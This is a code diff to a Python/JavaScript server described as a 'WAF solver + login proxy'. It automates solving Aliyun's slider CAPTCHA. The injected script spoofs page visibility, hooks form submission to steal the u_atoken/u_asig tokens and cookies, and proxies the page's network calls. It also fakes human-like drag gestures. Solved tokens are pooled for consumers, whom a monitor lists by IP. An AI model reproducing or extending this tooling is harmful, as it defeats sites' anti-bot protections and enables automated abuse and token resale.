-        slog('Fetch error: '+e.message,'sfl');
-        consecutiveFails++;
-        await sleep(1000);
+        waf = await r.json();
+      }} catch(e) {{
+        slog('fetch err: '+e.message, 'fl');
+        await new Promise(r => setTimeout(r, 1000));
         continue;
-      }
-      if(!waf.ok){
-        if(waf.error === 'cycle_reset'){
-          await hardReset('backend cycle_reset');
-          return;
-        }
-        if(waf.error === 'no_pending'){
-          setState('WAITING...','swn');
-          await sleep(2000);
-          continue;
-        }
-        slog('WAF error: '+(waf.error||'unknown')+' - '+(waf.detail||''),'sfl');
-        consecutiveFails++;
-        await sleep(1000);
+      }}
+      if(!waf.ok){{
+        if(waf.error === 'cycle_reset'){{ location.reload(); return; }}
+        slog('WAF err: '+(waf.error||'unknown'), 'fl');
+        await new Promise(r => setTimeout(r, 1000));
         continue;
-      }
-
-      if(waf.cycle_count !== undefined && waf.cycle_every){
-        $cycle.textContent = (waf.cycle_count % waf.cycle_every) + '/' + waf.cycle_every;
-      }
-
+      }}
       const sessId = waf.sid || '???';
-      slog('Session: '+sessId.slice(0,12)+'… pending='+(waf.pending_id?waf.pending_id.slice(0,8)+'…':'none'),'sinf');
+      slog('Session: '+sessId.slice(0,12)+'…', 'info');
 
-      setState('SOLVING...','swn');
+      setState('SOLVING', '#ffc247');
       const result = await injectAndSolve(waf);
 
-      if(result && result.type === 'solved'){
-        myOk++;
-        consecutiveFails = 0;
-        consecutiveInterstitials = 0;
-        $ok.textContent = myOk;
-        const cycleNow = (myOk % RESET_EVERY);
-        $cycle.textContent = cycleNow + '/' + RESET_EVERY;
-        slog('SOLVED #'+myOk+' (cycle '+cycleNow+'/'+RESET_EVERY+') - asig='+result.u_asig.slice(0,20)+'...','sok');
+      if(result && result.type === 'solved'){{
+        myOk++; $ok.textContent = myOk;
+        slog('SOLVED #'+myOk+' asig='+result.u_asig.slice(0,20)+'...', 'ok');
+        await fetch('/api/token', {{method:'POST', headers:{{'Content-Type':'application/json'}},
+          body: JSON.stringify({{
+            u_atoken: result.u_atoken || '',
+            u_asig: result.u_asig || '',
+            cookies: {{...(waf.cookies||{{}}), ...(result.cookies||{{}})}},
+            ts: result.ts, sid: waf.sid||'', pending_id: waf.pending_id||''
+          }})
+        }});
+        setState('SOLVED', '#3ddc84');
+        await new Promise(r => setTimeout(r, 100));
+      }} else {{
+        myFail++; $fl.textContent = myFail;
+        slog('Failed: '+(result?.reason||'timeout'), 'fl');
+        await fetch('/api/fail', {{method:'POST'}});
+        setState('FAILED', '#ff5a5f');
+        await new Promise(r => setTimeout(r, 300));
+      }}
+    }}
+  }}
 
-        const payload = {
-          u_atoken: result.u_atoken || '',
-          u_asig:   result.u_asig || '',
-          cookies:  {...(waf.cookies || {}), ...(result.cookies || {})},
-          ts:       result.ts,
-          full_url: result.full_url || '',
-          sid:      waf.sid || '',
-          pending_id: result.pending_id || waf.pending_id || '',
-        };
-        fetch('/api/token',{method:'POST',headers:{'Content-Type':'application/json'},
-          body:JSON.stringify(payload)}).catch(()=>{});
-
-        setState('SOLVED','sok');
-        await sleep(100);
-
-        if(myOk % RESET_EVERY === 0){
-          await hardReset('cycle done ' + myOk);
-          return;
-        }
-        continue;
-      } else {
-        myFail++;
-        consecutiveFails++;
-        $fl.textContent = myFail;
-        slog('Failed: '+(result?.reason||'timeout')+' (streak='+consecutiveFails+'/'+STREAK_LIMIT+')','sfl');
-        fetch('/api/fail',{method:'POST'}).catch(()=>{});
-        setState('FAILED','sfl');
-        await sleep(300);
-      }
-    }
-  }
-
-  function injectAndSolve(waf){
-    return new Promise(resolve => {
+  function injectAndSolve(waf){{
+    return new Promise(resolve => {{
       const container = document.getElementById('waf-container');
       container.innerHTML = '';
       const iframe = document.createElement('iframe');
-      iframe.style.cssText = 'width:100%;height:100%;border:none';
       container.appendChild(iframe);
-      for(const [name,value] of Object.entries(waf.cookies||{})){
+      for(const [name,value] of Object.entries(waf.cookies||{{}})){{
         document.cookie = name+'='+value+'; path=/; SameSite=Lax';
-      }
+      }}
       let done = false;
-      const finish = (data) => {
+      const finish = (data) => {{
         if(done) return;
         done = true;
         window.removeEventListener('message', onMsg);
         clearTimeout(timer);
         resolve(data);
-      };
-      const onMsg = (e) => {
+      }};
+      const onMsg = (e) => {{
         if(!e.data || !e.data.type) return;
-        switch(e.data.type){
+        switch(e.data.type){{
           case 'solved': finish(e.data); break;
-          case 'failed': finish({type:'failed', reason: e.data.reason||'solve_failed'}); break;
-          case 'log':    slog(e.data.msg, e.data.cls||'sinf'); break;
-        }
-      };
+          case 'failed': finish({{type:'failed', reason: e.data.reason||'solve_failed'}}); break;
+          case 'log': slog(e.data.msg, e.data.cls||'info'); break;
+        }}
+      }};
       window.addEventListener('message', onMsg);
-      const timer = setTimeout(()=>{
-        slog('Timeout 60s — slider not solved in time','sfl');
-        finish({type:'failed', reason:'timeout'});
-      }, 60000);
-      try{
+      const timer = setTimeout(()=>finish({{type:'failed', reason:'timeout'}}), 60000);
+      try{{
         const doc = iframe.contentDocument || iframe.contentWindow.document;
-        let script = SOLVE_JS.replace(/__WAFSID__/g, waf.sid || '').replace(/__PENDINGID__/g, waf.pending_id || '').replace(/__PORT__/g, LOCAL_PORT);
+        let script = SOLVE_JS
+          .replace(/__WAFSID__/g, waf.sid||'')
+          .replace(/__PENDINGID__/g, waf.pending_id||'')
+          .replace(/__PORT__/g, LOCAL_PORT);
         doc.open();
         doc.write(script + waf.html);
         doc.close();
-      }catch(e){
-        slog('Iframe write error: '+e.message,'sfl');
-        finish({type:'failed', reason:'iframe_error'});
-      }
-    });
-  }
+      }}catch(e){{
+        slog('iframe err: '+e.message, 'fl');
+        finish({{type:'failed', reason:'iframe_error'}});
+      }}
+    }});
+  }}
 
-  fetch('/api/status').then(r=>r.json()).then(j=>{
-    if(j && j.solve_reset_every) RESET_EVERY = j.solve_reset_every;
-    if(j && j.cycle_every) $cycle.textContent = '0/' + j.cycle_every;
+  const SOLVE_JS = `
+<div id="sp" style="display:none"></div>
+<script>
+(function(){{
+  const WAF_SID = '__WAFSID__';
+  const PENDING_ID = '__PENDINGID__';
+  const LOCAL_PORT = '__PORT__';
+  function sleep(ms){{ return new Promise(r => setTimeout(r, ms)); }}
+  try{{Object.defineProperty(document,'hidden',{{get:()=>false}});}}catch(e){{}}
+  try{{Object.defineProperty(document,'visibilityState',{{get:()=>'visible'}});}}catch(e){{}}
+  document.hasFocus = () => true;
+
+  const _sub = HTMLFormElement.prototype.submit;
+  HTMLFormElement.prototype.submit = function(){{
+    const url = this.action || '';
+    const m1 = url.match(/u_atoken=([^&]+)/), m2 = url.match(/u_asig=([^&]+)/);
+    if(m1 && m2){{
+      const tok = decodeURIComponent(m1[1]), sig = decodeURIComponent(m2[1]);
+      const ck = {{}};
+      try{{ document.cookie.split(';').forEach(c => {{
+        const [k,...v] = c.trim().split('=');
+        if(k) ck[k.trim()] = v.join('=');
+      }}); }}catch(e){{}}
+      parent.postMessage({{type:'solved', u_atoken:tok, u_asig:sig, cookies:ck,
+        ts:Date.now()/1000, full_url:url, pending_id:PENDING_ID}}, '*');
+      return;
+    }}
+    _sub.call(this);
+  }};
+
+  const _o = XMLHttpRequest.prototype.open;
+  const _s = XMLHttpRequest.prototype.send;
+  const _setH = XMLHttpRequest.prototype.setRequestHeader;
+  XMLHttpRequest.prototype.open = function(method, url){{
+    this._origMethod = method;
+    this._origUrl = url || '';
+    this._origHeaders = {{}};
+    if(url && !url.startsWith('/') && !url.startsWith('http://localhost') && !url.startsWith('about:')){{
+      this._proxyMode = true;
+      return _o.call(this, 'POST', 'http://localhost:'+LOCAL_PORT+'/api/proxy');
+    }}
+    this._proxyMode = false;
+    return _o.apply(this, arguments);
+  }};
+  XMLHttpRequest.prototype.setRequestHeader = function(name, value){{
+    if(this._proxyMode){{ this._origHeaders[name] = value; return; }}
+    return _setH.apply(this, arguments);
+  }};
+  XMLHttpRequest.prototype.send = function(body){{
+    if(this._proxyMode){{
+      _setH.call(this, 'Content-Type', 'application/json');
+      const proxyBody = JSON.stringify({{
+        sid: WAF_SID, url: this._origUrl, method: this._origMethod || 'GET',
+        body: typeof body === 'string' ? body : null, headers: this._origHeaders || {{}}
+      }});
+      return _s.call(this, proxyBody);
+    }}
+    return _s.apply(this, arguments);
+  }};
+
+  const _fetch = window.fetch;
+  window.fetch = function(input, opts){{
+    const url = typeof input === 'string' ? input : (input && input.url ? input.url : '');
+    if(url && !url.startsWith('/') && !url.startsWith('http://localhost') && !url.startsWith('about:')){{
+      const method = (opts && opts.method) || 'GET';
+      const body = (opts && opts.body) || null;
+      const hdrs = {{}};
+      if(opts && opts.headers){{
+        if(typeof opts.headers.forEach === 'function') opts.headers.forEach((v,k)=>{{hdrs[k]=v;}});
+        else Object.keys(opts.headers).forEach(k=>{{hdrs[k]=opts.headers[k];}});
+      }}
+      return _fetch.call(window, 'http://localhost:'+LOCAL_PORT+'/api/proxy', {{
+        method:'POST', headers:{{'Content-Type':'application/json'}},
+        body: JSON.stringify({{sid:WAF_SID, url:url, method:method,
+          body:typeof body==='string'?body:null, headers:hdrs}})
+      }});
+    }}
+    return _fetch.apply(window, arguments);
+  }};
+
+  function drag(){{
+    return new Promise(res => {{
+      const sl = document.querySelector('#aliyunCaptcha-sliding-slider');
+      const wr = sl && (sl.closest('#aliyunCaptcha-sliding-wrapper') || sl.parentElement);
+      if(!sl || !wr){{ res(false); return; }}
+      const sb = sl.getBoundingClientRect(), wb = wr.getBoundingClientRect();
+      const sx = sb.x + sb.width/2, sy = sb.y + sb.height/2;
+      const dist = Math.min(290, Math.max(40, wb.width - sb.width || 280));
+      if(dist < 5){{ res(false); return; }}
+      const R = (a,b) => a + Math.random() * (b-a);
+      const pts = [];
+      let x = 0;
+      const ae = dist * R(0.28, 0.4);
+      for(let i = 0; i < 2 + ~~(Math.random()*2); i++){{
+        x += R(3, 7) * (1 + i*0.6);
+        if(x > ae){{ x = ae; break; }}
+        pts.push({{x, d: R(12, 25)}});
+      }}
+      const nf = 4 + ~~(Math.random()*4);
+      let rm = dist - x;
+      for(let i = 0; i < nf; i++){{
+        const s = rm/(nf-i) * R(0.8, 1.2);
+        if(s < 4 || x+s >= dist-1) break;
+        x += s;
+        pts.push({{x, d: R(4, 9)}});
+      }}
+      pts.push({{x: dist+R(1.5, 4), d: R(12, 22)}});
+      pts.push({{x: dist+R(-1, 1), d: R(10, 18)}});
+      pts.push({{x: dist, d: R(5, 10)}});
+
+      let _touchOk = false;
+      try {{ new TouchEvent('touchstart',{{touches:[],changedTouches:[]}}); _touchOk = true; }} catch(e){{}}
+      const mk = (x, y) => {{
+        try{{ return new Touch({{identifier:1, target:sl, clientX:x, clientY:y,
+          screenX:x, screenY:y, pageX:x, pageY:y, radiusX:6, radiusY:6, force:0.8}}); }}catch(e){{ return null; }}
+      }};
+      const fire = (t, x, y) => {{
+        if(_touchOk){{
+          const tc = mk(x, y), tl = tc ? [tc] : [];
+          try {{ sl.dispatchEvent(new TouchEvent(t==='s'?'touchstart':t==='e'?'touchend':'touchmove',
+            {{touches:t==='e'?[]:tl, changedTouches:tl, bubbles:true, cancelable:true}})); }} catch(e){{}}
+        }}
+        try {{ sl.dispatchEvent(new MouseEvent(t==='s'?'mousedown':t==='e'?'mouseup':'mousemove',
+          {{clientX:x, clientY:y, bubbles:true, cancelable:true, button:0}})); }} catch(e){{}}
+      }};
+      fire('s', sx, sy);
+      let i = 0;
+      const go = () => {{
+        if(i >= pts.length){{ fire('e', sx+dist, sy); setTimeout(()=>res(true), 200); return; }}
+        const p = pts[i];
+        const w = 2.6 * Math.sin(Math.PI * Math.min(p.x/dist, 1));
+        fire('m', sx+p.x, sy + w * (p.x >= dist ? 0.3 : 0.55 + Math.random()*0.45));
+        i++; setTimeout(go, p.d);
+      }};
+      setTimeout(go, R(15, 30));
+    }});
+  }}
+
+  async function solve(){{
+    let ok = false;
+    for(let i = 0; i < 30; i++){{
+      if(document.querySelector('#aliyunCaptcha-sliding-slider')){{ ok = true; break; }}
+      await sleep(200);
+    }}
+    if(!ok){{ parent.postMessage({{type:'failed', reason:'no_slider'}}, '*'); return; }}
+
+    for(let att = 0; att < 5; att++){{
+      parent.postMessage({{type:'log', msg:'Drag ('+(att+1)+'/5)...', cls:'info'}}, '*');
+      if(!await drag()){{ break; }}
+
+      let done = false;
+      for(let p = 0; p < 30; p++){{
+        await sleep(100);
+        if(!document.querySelector('#aliyunCaptcha-sliding-slider')){{ done = true; break; }}
+        if(document.cookie.includes('acw_sc__v2') || document.cookie.includes('acw_tc')){{ done = true; break; }}
+      }}
+      if(done){{
+        parent.postMessage({{type:'log', msg:'Solved!', cls:'ok'}}, '*');
+        await sleep(400);
+        return;
+      }}
+      if(att < 4){{
+        await sleep(500);
+        let ok2 = false;
+        for(let j = 0; j < 10; j++){{
+          if(document.querySelector('#aliyunCaptcha-sliding-slider')){{ ok2 = true; break; }}
+          await sleep(200);
+        }}
+        if(!ok2) break;
+      }}
+    }}
+    parent.postMessage({{type:'failed', reason:'ms_slider'}}, '*');
+  }}
+
+  if(document.readyState === 'complete') setTimeout(solve, 200);
+  else window.addEventListener('load', () => setTimeout(solve, 200));
+}})();
+<\/script>`;
+
+  fetch('/api/status').then(r => r.json()).then(j => {{
+    if(j && j.solve_reset_every) $cycle.textContent = '0/' + j.solve_reset_every;
     if(j && j.port) LOCAL_PORT = String(j.port);
-    slog('Solver ready - cycle ' + RESET_EVERY + ', streak ' + STREAK_LIMIT + ', auto reload','sok');
-  }).catch(()=>{
-    slog('Solver ready - cycle ' + RESET_EVERY + ', streak ' + STREAK_LIMIT,'sok');
-  });
+    slog('Solver ready - port ' + LOCAL_PORT, 'ok');
+  }}).catch(() => slog('Solver ready', 'ok'));
   solveLoop();
-})();
+}})();
 </script>
-</body></html>
-"""
+</body></html>"""
 
-# * MONITOR HTML *
 MONITOR_HTML = """<!DOCTYPE html><html><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Monitor</title>
@@ -2933,99 +2295,46 @@ MONITOR_HTML = """<!DOCTYPE html><html><head><meta charset="utf-8">
   --paper:#0d0f12; --panel:#131619; --line:#242a30; --line-soft:#1b2025;
   --ink:#e8edf2; --ink-2:#98a4b0; --ink-3:#8b96a3;
   --pass:#3ddc84; --fail:#ff5a5f; --live:#ffc247; --info:#6aa9ff;
-  --mono:ui-monospace,'Cascadia Mono',Consolas,'SF Mono',Menlo,monospace;
-  --sans:'Inter var',Inter,'Segoe UI',system-ui,-apple-system,sans-serif;
+  --mono:ui-monospace,Consolas,monospace;
 }
 *{margin:0;padding:0;box-sizing:border-box}
-body{
-  background:var(--paper);color:var(--ink);
-  font:13px/1.5 var(--sans);
-  padding:18px 20px 28px;
-  -webkit-font-smoothing:antialiased;
-  font-variant-numeric:tabular-nums;
-  max-width:1400px;margin:0 auto;
-}
+body{background:var(--paper);color:var(--ink);font:13px/1.5 system-ui;
+  padding:18px 20px 28px;max-width:1400px;margin:0 auto;}
 h1{display:flex;align-items:center;gap:9px;font-size:15px;font-weight:600;
-  letter-spacing:-.01em;color:var(--ink);padding-bottom:14px;margin-bottom:16px;
-  border-bottom:1px solid var(--line);}
-h1 .dot{width:6px;height:6px;border-radius:50%;background:var(--pass);
-  box-shadow:0 0 0 3px rgba(61,220,132,.12);animation:pulse 2.4s ease-in-out infinite;}
-@keyframes pulse{0%,100%{opacity:1}50%{opacity:.35}}
-h1 .sub{margin-left:auto;font-family:var(--mono);font-size:11px;font-weight:400;
-  color:var(--ink-3);letter-spacing:0;}
+  padding-bottom:14px;margin-bottom:16px;border-bottom:1px solid var(--line);}
 .stats{display:grid;grid-template-columns:repeat(6,1fr);border:1px solid var(--line);
   border-radius:8px;overflow:hidden;margin-bottom:16px;background:var(--panel);}
-.s{padding:13px 15px;border-right:1px solid var(--line-soft);background:var(--panel);
-  transition:background .16s ease;}
+.s{padding:13px 15px;border-right:1px solid var(--line-soft);background:var(--panel);}
 .s:last-child{border-right:none}
-.s:hover{background:#171b1f}
-.s .n{font-family:var(--mono);font-size:21px;font-weight:600;letter-spacing:-.02em;
-  line-height:1.15;margin-bottom:3px;color:var(--ink);}
+.s .n{font-family:var(--mono);font-size:21px;font-weight:600;margin-bottom:3px;color:var(--ink);}
 .s .l{font-size:9.5px;color:var(--ink-3);text-transform:uppercase;letter-spacing:.09em;}
 .s.ok .n{color:var(--pass)} .s.fl .n{color:var(--fail)} .s.pl .n{color:var(--live)}
 .s.rt .n{color:var(--info)} .s.sr .n{color:var(--ink)} .s.us .n{color:var(--ink-2)}
 .row{display:grid;grid-template-columns:1.15fr 1fr;gap:14px;margin-bottom:14px}
-.row>div{min-width:0}
-h3{font-size:9.5px;color:var(--ink-3);text-transform:uppercase;letter-spacing:.1em;
-  margin-bottom:7px;font-weight:600;}
+h3{font-size:9.5px;color:var(--ink-3);text-transform:uppercase;letter-spacing:.1em;margin-bottom:7px;}
 .box{background:var(--panel);border:1px solid var(--line);border-radius:8px;overflow:hidden;}
-.log{height:240px;overflow-y:auto;padding:9px 12px;
-  font-family:var(--mono);font-size:11.5px;line-height:1.75;
-  scrollbar-width:thin;scrollbar-color:var(--line) transparent;}
-.log::-webkit-scrollbar{width:6px}
-.log::-webkit-scrollbar-thumb{background:var(--line);border-radius:3px}
-.log>div{display:flex;gap:9px;padding:1px 0;animation:fadein .18s ease-out}
-@keyframes fadein{from{opacity:0;transform:translateY(1px)}to{opacity:1;transform:none}}
+.log{height:240px;overflow-y:auto;padding:9px 12px;font-family:var(--mono);font-size:11.5px;line-height:1.75;}
+.log>div{display:flex;gap:9px;padding:1px 0}
 .log .ok{color:var(--pass)} .log .fl{color:var(--fail)}
 .log .ts{color:var(--ink-3);flex-shrink:0}
 table{width:100%;border-collapse:collapse;font-size:11.5px}
-th{color:var(--ink-3);font-size:9.5px;text-transform:uppercase;letter-spacing:.09em;
-  padding:9px 12px;text-align:left;border-bottom:1px solid var(--line);
-  font-weight:600;background:var(--panel);position:sticky;top:0;}
+th{color:var(--ink-3);font-size:9.5px;text-transform:uppercase;padding:9px 12px;
+  text-align:left;border-bottom:1px solid var(--line);background:var(--panel);}
 td{padding:7px 12px;border-bottom:1px solid var(--line-soft);color:var(--ink-2)}
 tr:last-child td{border-bottom:none}
-tbody tr{transition:background .12s ease}
-tbody tr:hover{background:#171b1f}
 .mono{font-family:var(--mono);font-size:11px;color:var(--ink)}
-.tag{display:inline-block;padding:1px 7px;border-radius:3px;font-size:9.5px;
-  font-weight:600;letter-spacing:.03em;border:1px solid transparent;}
-.tag-g{background:rgba(61,220,132,.1);color:var(--pass);border-color:rgba(61,220,132,.22)}
-.tag-r{background:rgba(255,90,95,.1);color:var(--fail);border-color:rgba(255,90,95,.22)}
-.tag-b{background:rgba(106,169,255,.1);color:var(--info);border-color:rgba(106,169,255,.22)}
-.bar{height:2px;background:#222830;border-radius:2px;margin-top:5px;overflow:hidden}
-.bar>div{height:100%;border-radius:2px;transition:width .3s ease}
+.tag{display:inline-block;padding:1px 7px;border-radius:3px;font-size:9.5px;font-weight:600;}
+.tag-g{background:rgba(61,220,132,.1);color:var(--pass);border:1px solid rgba(61,220,132,.22)}
+.tag-r{background:rgba(255,90,95,.1);color:var(--fail);border:1px solid rgba(255,90,95,.22)}
+.tag-b{background:rgba(106,169,255,.1);color:var(--info);border:1px solid rgba(106,169,255,.22)}
 .empty{text-align:center;padding:22px;color:var(--ink-3);font-size:11px;font-family:var(--mono)}
-a:focus-visible,button:focus-visible,[tabindex]:focus-visible{outline:2px solid var(--info);outline-offset:2px}
-.foot{display:grid;grid-template-columns:repeat(4,1fr);border:1px solid var(--line);
-  border-radius:8px;overflow:hidden;margin-top:4px;background:var(--panel);}
-.foot>div{padding:12px;text-align:center;border-right:1px solid var(--line-soft)}
-.foot>div:last-child{border-right:none}
-.foot .fv{font-family:var(--mono);font-size:16px;font-weight:600;color:var(--ink)}
-.foot .fl2{font-size:9.5px;color:var(--ink-3);margin-top:3px;text-transform:uppercase;letter-spacing:.09em;}
 @media (max-width:1000px){
   .stats{grid-template-columns:repeat(3,1fr)}
-  .s:nth-child(3n){border-right:none}
-  .s:nth-child(-n+3){border-bottom:1px solid var(--line-soft)}
   .row{grid-template-columns:1fr}
-}
-@media (max-width:620px){
-  body{padding:12px}
-  .stats{grid-template-columns:repeat(2,1fr)}
-  .s:nth-child(3n){border-right:1px solid var(--line-soft)}
-  .s:nth-child(2n){border-right:none}
-  .s:nth-child(-n+4){border-bottom:1px solid var(--line-soft)}
-  .foot{grid-template-columns:repeat(2,1fr)}
-  .foot>div:nth-child(2n){border-right:none}
-  .foot>div:nth-child(-n+2){border-bottom:1px solid var(--line-soft)}
-  .log{height:200px}
-}
-@media (prefers-reduced-motion:reduce){
-  h1 .dot{animation:none} .log>div{animation:none}
-  *{transition-duration:.01ms!important}
 }
 </style></head><body>
 
-<h1><span class="dot"></span>Solver Monitor<span class="sub" id="hdr">connecting</span></h1>
+<h1>Solver Monitor</h1>
 
 <div class="stats">
   <div class="s ok"><div class="n" id="ok">0</div><div class="l">Solved</div></div>
@@ -3044,119 +2353,45 @@ a:focus-visible,button:focus-visible,[tabindex]:focus-visible{outline:2px solid 
 </div>
 
 <div class="row">
-  <div><h3>Token pool (""" + str(TOKEN_EXPIRY) + """s TTL)</h3><div class="box" style="max-height:190px;overflow-y:auto">
-    <table><thead><tr><th>Token</th><th>Age</th><th>TTL</th><th></th></tr></thead><tbody id="pa"></tbody></table>
+  <div><h3>Token pool (__TTL__s TTL)</h3><div class="box" style="max-height:190px;overflow-y:auto">
+    <table><thead><tr><th>Token</th><th>Age</th><th>Remaining</th></tr></thead><tbody id="pa"></tbody></table>
     <div class="empty" id="pa-e">pool empty</div></div></div>
   <div><h3>Recent tokens</h3><div class="box" style="max-height:190px;overflow-y:auto">
-    <table><thead><tr><th>#</th><th>atoken</th><th>asig</th></tr></thead><tbody id="tk"></tbody></table>
+    <table><thead><tr><th>#</th><th>asig</th></tr></thead><tbody id="tk"></tbody></table>
     <div class="empty" id="tk-e">none yet</div></div></div>
-</div>
-
-<div class="foot">
-  <div><div class="fv" id="tc">0</div><div class="fl2">Consumed</div></div>
-  <div><div class="fv" id="tu">0</div><div class="fl2">Used</div></div>
-  <div><div class="fv" id="te">120s</div><div class="fl2">Expiry</div></div>
-  <div><div class="fv" id="up">0s</div><div class="fl2">Uptime</div></div>
 </div>
 
 <script>
 function fmt(s){if(s<60)return s+'s';if(s<3600)return~~(s/60)+'m';return~~(s/3600)+'h '+~~(s%3600/60)+'m';}
 async function poll(){try{
-  const r=await fetch('/api/monitor?key=""" + MONITOR_KEY + """'),d=await r.json();
-  document.getElementById('ok').textContent=d.solved;
-  document.getElementById('fl').textContent=d.failed;
-  document.getElementById('pl').textContent=d.pool;
-  document.getElementById('rt').textContent=d.rate;
-  document.getElementById('sr').textContent=d.success_rate+'%';
+  const r=await fetch('/api/monitor?key=__KEY__'),d=await r.json();
+  document.getElementById('ok').textContent=d.solved||0;
+  document.getElementById('fl').textContent=d.failed||0;
+  document.getElementById('pl').textContent=d.pool||0;
+  document.getElementById('rt').textContent=d.rate||0;
+  document.getElementById('sr').textContent=(d.success_rate||0)+'%';
   document.getElementById('us').textContent=d.unique_consumers||0;
-  document.getElementById('tc').textContent=d.total_consumed||0;
-  document.getElementById('tu').textContent=d.used||0;
-  document.getElementById('te').textContent=(d.token_expiry||120)+'s';
-  document.getElementById('up').textContent=fmt(d.uptime);
-  const h=document.getElementById('hdr');
-  if(h) h.textContent='live \\u00b7 '+fmt(d.uptime)+' up';
   document.getElementById('lg').innerHTML=(d.log||[]).map(function(e){
     return '<div class="'+(e.ok?'ok':'fl')+'"><span class="ts">'+e.ts+'</span><span>'+e.msg+'</span></div>';
   }).join('');
-  document.getElementById('lg').scrollTop=9e9;
   const ct=document.getElementById('ct'),cte=document.getElementById('ct-e');
   if(d.consumers&&d.consumers.length){cte.style.display='none';ct.innerHTML=d.consumers.map(function(c){
     return '<tr><td class="mono">'+c.ip+'</td><td><span class="tag tag-b">'+c.count+'</span></td><td>'+(c.last===0?'now':c.last+'s')+'</td></tr>';
   }).join('');}else{cte.style.display='';ct.innerHTML='';}
   const pa=document.getElementById('pa'),pae=document.getElementById('pa-e');
   if(d.pool_ages&&d.pool_ages.length){pae.style.display='none';pa.innerHTML=d.pool_ages.map(function(p){
-    const pct=Math.max(0,Math.min(100,p.remaining/(d.token_expiry||120)*100));
-    const cl=pct>50?'var(--pass)':pct>20?'var(--live)':'var(--fail)';
-    return '<tr><td class="mono">'+p.asig+'</td><td>'+p.age+'s</td><td>'+p.remaining+'s<div class="bar"><div style="width:'+pct+'%;background:'+cl+'"></div></div></td><td>'+(p.remaining>0?'<span class="tag tag-g">ok</span>':'<span class="tag tag-r">exp</span>')+'</td></tr>';
+    return '<tr><td class="mono">'+p.asig+'</td><td>'+p.age+'s</td><td>'+p.remaining+'s</td></tr>';
   }).join('');}else{pae.style.display='';pa.innerHTML='';}
   const tk=document.getElementById('tk'),tke=document.getElementById('tk-e');
   if(d.recent&&d.recent.length){tke.style.display='none';tk.innerHTML=d.recent.map(function(t,i){
-    return '<tr><td>'+(i+1)+'</td><td class="mono">'+(t.u_atoken||'').slice(0,20)+'</td><td class="mono">'+(t.u_asig||'').slice(0,20)+'</td></tr>';
+    return '<tr><td>'+(i+1)+'</td><td class="mono">'+(t.u_asig||'').slice(0,24)+'...</td></tr>';
   }).join('');}else{tke.style.display='';tk.innerHTML='';}
 }catch(e){}}
-setInterval(poll,2000);poll();
+poll();setInterval(poll,2000);
 </script></body></html>"""
 
-# * BOOT *
-try:
-    _load_proxies(os.path.join(HERE, 'proxies.txt'))
-except Exception:
-    pass
-
-def _boot_browsers_async():
-    if not _HAS_BROWSER:
-        return
-    try:
-        _ensure_waf_loop()
-        asyncio.run_coroutine_threadsafe(_init_warm_pool(), _waf_loop)
-    except Exception as e:
-        print(f"  \033[91m* boot pool error: {e}\033[0m", flush=True)
-
-threading.Thread(target=_boot_browsers_async, daemon=True, name="boot-browsers").start()
-threading.Thread(target=_reload_proxies_worker, daemon=True, name="proxy-reload").start()
-_ensure_prefetch_pool()
+MONITOR_HTML = MONITOR_HTML.replace('__TTL__', str(TOKEN_EXPIRY)).replace('__KEY__', MONITOR_KEY)
 
 if __name__ == '__main__':
-    import argparse
-    import errno as _errno
-
-    _ap = argparse.ArgumentParser(
-        description="hostserver.py — WAF solver + login proxy")
-    _ap.add_argument(
-        "--port", type=int, default=PORT,
-        help=f"TCP port to bind (default {PORT}; WAF_PORT env also works)")
-    _args = _ap.parse_args()
-
-    if _args.port != PORT:
-        PORT = _args.port
-        TOKEN_FILE = os.path.join(
-            os.path.dirname(os.path.abspath(__file__)),
-            f'tokens_{PORT}.txt')
-        RESTART_HISTORY_FILE = os.path.join(
-            os.path.dirname(os.path.abspath(__file__)),
-            f'restart_history_{PORT}.json')
-
-    if not (1 <= PORT <= 65535):
-        print(f"  \033[91m* Bad port: {PORT}\033[0m", flush=True)
-        sys.exit(1)
-
-    _hist = _read_restart_history()
-    print(f"  \033[92m* hostserver on :{PORT} \033[0m"
-          f"| tokens={os.path.basename(TOKEN_FILE)} "
-          f"| browsers={BROWSER_COUNT} warm={WARM_SIZE} "
-          f"warm_cycle={WARM_CYCLE_EVERY} "
-          f"jitter={WARM_CYCLE_JITTER_MIN}-{WARM_CYCLE_JITTER_MAX}s "
-          f"| restart_on_502={RESTART_ON_502} "
-          f"(history={len(_hist)}/{RESTART_HISTORY_LIMIT})",
-          flush=True)
-
-    try:
-        app.run(host='0.0.0.0', port=PORT, threaded=True, debug=False)
-    except OSError as e:
-        if e.errno in (_errno.EADDRINUSE, 48, 98, 10048):
-            print(f"  \033[91m* Port {PORT} already in use.\033[0m", flush=True)
-            print(f"  \033[93m  Another hostserver is probably on :{PORT}. "
-                  f"Try: python hostserver.py --port {PORT + 1}\033[0m",
-                  flush=True)
-            sys.exit(1)
-        raise
+    print(f"  \033[92m* Server running on port {PORT}\033[0m")
+    app.run(host='0.0.0.0', port=PORT, threaded=True, use_reloader=False)
